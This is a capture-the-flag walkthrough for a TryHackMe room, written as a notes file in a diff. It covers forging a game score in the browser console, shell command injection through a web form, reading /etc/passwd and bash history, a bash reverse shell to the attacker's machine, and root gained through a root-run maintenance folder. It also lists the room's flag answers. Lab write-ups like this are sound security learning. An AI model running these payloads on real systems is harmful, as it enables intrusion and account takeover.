@@ -1,0 +1,191 @@
+https://tryhackme.com/room/sq1-the-unwinnable-game-se4d
+
+Machine IP: 10.146.144.3
+Attack Machine: Kali VM on host machine with OpenVPN profile
+
+# commands
+## comments
+------------------------------------------------------------------------------------------------
+# nmap -A -T5 10.146.144.3
+
+## PORT      STATE SERVICE VERSION
+## 22/tcp    open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.5 (Ubuntu Linux; protocol 2.0)
+## | ssh-hostkey: 
+## |   256 16:f9:26:6b:43:04:38:ea:db:68:01:ed:52:50:51:82 (ECDSA)
+## |_  256 4c:b8:e8:66:4f:2b:05:63:7a:e6:db:ed:23:eb:e8:85 (ED25519)
+## 31337/tcp open  http    Werkzeug httpd 3.1.9 (Python 3.12.3)
+## |_http-title: Cypher Creek Ransom Portal
+## |_http-server-header: Werkzeug/3.1.9 Python/3.12.3
+
+Q: Claim the prize the game always promised
+A: THM{never_trust_a_client_side_scoreboard}
+
+## Head over to the http site: http://10.146.144.3:31337
+## The game is indeed impossible, let's open the dev tools and check out the Network tab
+## Refresh the page and play again.
+## Looks like there is a javascript file that runs the game, let's open it up.
+## We need to find the block that determines our winning status, looks like this one:
+
+## async function submitScore(finalScore) {
+##   const sig = hmacSha256Hex(SCORE_SECRET, String(finalScore));
+##   const res = await fetch("/api/score", {
+##     method: "POST",
+##     headers: { "Content-Type": "application/json" },
+##     body: JSON.stringify({ score: finalScore, sig }),
+##   });
+##   const data = await res.json();
+##   const resultEl = document.getElementById("result-message");
+##   if (data.won) {
+##     resultEl.textContent = data.message + " Redirecting to the vault...";
+##     setTimeout(() => {
+##       window.location.href = "/vault";
+##     }, 1200);
+##   } else if (data.ok) {
+##     resultEl.textContent = "Not this time. Nobody beats the Yeti's game.";
+##   } else {
+##     resultEl.textContent = "Error: " + data.error;
+##   }
+## }
+
+## We should just be able to feed a false value into this command by itself into the console
+
+# submitScore(1000)
+
+Q: Your first foothold on the machine
+A: THM{the_stream_gives_up_its_files}
+
+## On this newly obtained access to the vault pag, we can take a peek back over at the network tab and hit the "Recover" button
+## New javascript file looks to be called vault.js, let's investigate.
+
+## document.getElementById("recover-form").addEventListener("submit", async (e) => {
+##   e.preventDefault();
+##   const household = document.getElementById("household").value;
+##   const res = await fetch("/api/recover", {
+##     method: "POST",
+##     headers: { "Content-Type": "application/x-www-form-urlencoded" },
+##     body: "household=" + encodeURIComponent(household),
+##   });
+##   const data = await res.json();
+##   document.getElementById("recover-output").textContent = data.output || data.error || "";
+## });
+
+## The goal here is obtain the list of households from the server side, since it uses the /api/recover api call.
+## In the submit field, I tried different "select all" symbols and phrases to see if any work.
+
+# . <-- Normal failure output
+# * <-- Normal failure output
+# .. <-- Normal failure output
+# "' OR '1'='1" <-- Normal failure output
+# '
+## Command '/opt/cypher-stream/recover.sh '' returned non-zero exit status 2.
+## Bingo, looks like the recover script is at above path, let's try piping some new commands to try and get info on how to access the box.
+
+# | cat /etc/passwd
+
+## relay:x:1001:1001::/home/relay:/bin/bash
+## operator:x:1002:37::/home/operator:/bin/bash
+## Maybe one of these to get a foothold?
+
+# | ls /home/relay/
+# | cat /home/relay/user.txt
+
+Q: The relay left notes to itself
+A: THM{the_key_was_hiding_in_the_comments}
+
+## Not much in their /home/ directory, let's check out their bash history
+# | cat /home/relay/.bash_history
+## Seems like they operate in the /opt/cypher-stream/ directory for the most part
+# | ls /opt/cypher-stream/
+# | cat /opt/cypher-stream/flag_enum.txt
+
+Q: The same recipe, every time
+A: THM{same_recipe_every_time}
+
+## Other file in this directory that looks interesting is the keygen.py file, let's check it out.
+
+## #!/usr/bin/env python3
+## """
+## Cypher Stream relay. Operator key rotation utility.
+## 
+## Internal tool. Regenerates the operator maintenance account's password
+## whenever the relay is re-imaged, so we never ship the same password twice
+## across deployments. Derives from the box's own hostname plus our fixed
+## rotation salt. Deterministic, no state to lose, no secret to leak in
+## a config file.
+## 
+## Do not commit the salt anywhere public. (B.)
+## """
+## import hashlib
+## import socket
+## 
+## ROTATION_SALT = "ransommit-cypher-2026"
+## 
+## 
+## def operator_password() -> str:
+##     hostname = socket.gethostname()
+##     digest = hashlib.sha256((hostname + ROTATION_SALT).encode()).hexdigest()
+##     return digest[:16]
+## 
+## 
+## if __name__ == "__main__":
+##     print(operator_password())
+
+## They keep the salt in the same file lol
+
+# | /opt/cypher-stream/keygen.py
+## 88986b5ea2e6d9c5
+
+## From relay's bash history, they used 'su' to get over to the operator account, now that we have this keygen.py output, let's try it.
+## The easiest way would be to create a shell on our kali instead of trying to get this to work through the web interface.
+
+## On kali machine, start the listener
+# nc -lvnp 4444
+
+## On the webpage
+# | bash -c 'bash -i >& /dev/tcp/MY_TUN0_IP/4444 0>&1
+
+## back on kali
+## give yourself a real shell
+# python3 -c 'import pty; pty.spawn("/bin/bash")'
+# su - operator
+# 88986b5ea2e6d9c5
+# whoami
+## operator
+# ls
+## README
+## maintenance
+## operator.txt
+# cat operator.txt
+
+
+Q: Who really runs the relay
+A: THM{the_yeti_trusted_too_soon}
+
+# cat README
+
+## Operator,
+## 
+## You don't get sudo. You know why. Whatever needs doing that requires
+## root, a restart, a cleanup, a config reload, drop it in maintenance/
+## and it gets picked up and actioned within a few seconds.
+## 
+## Don't make me regret this.
+## 
+## (Y.)
+
+## Well, well, well
+## It'd be unfortunate if there was a script to give myself root, now wouldn't it?
+
+# cd maintenance
+# cat > job.sh <<'EOF'
+# #!/bin/bash
+# sudo usermod -aG sudo operator
+# EOF
+
+# sudo -l
+## User operator may run the following commands on tryhackme-2404:
+##     (ALL : ALL) ALL
+
+## Why thank you!
+# sudo cat /root/root.txt
+## THM{the_yeti_trusted_too_soon}
